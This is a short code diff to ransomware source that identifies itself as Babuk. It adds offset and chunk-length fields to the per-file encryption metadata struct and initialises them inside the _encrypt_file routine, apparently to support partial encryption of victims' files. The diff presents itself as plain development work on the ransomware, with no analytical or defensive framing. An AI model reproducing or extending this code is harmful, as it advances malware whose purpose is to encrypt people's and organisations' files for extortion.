@@ -158,6 +158,9 @@ struct BABUK_FILEMETA {
     LONGLONG                   flag2;
     LONGLONG                   flag3;
     LONGLONG                   flag4;
+    LONGLONG                 off_head;
+    LONGLONG                  off_mid;
+    DWORD                      clen;
 };
 
 static DWORD g_io = 0x100000;
@@ -230,6 +233,9 @@ DWORDLONG _encrypt_file(WCHAR* filePath) {
     babuk_meta.flag2 = 0x2121323032365f31;
     babuk_meta.flag3 = 0x5f5245564f434552;
     babuk_meta.flag4 = 0x2121584f424f4b;
+    babuk_meta.off_head = 0;
+    babuk_meta.off_mid = 0;
+    babuk_meta.clen = CONST_CHUNK;
 
     SetFileAttributesW(filePath, FILE_ATTRIBUTE_NORMAL);
     if (g_qfreq) QueryPerformanceCounter(&t0);
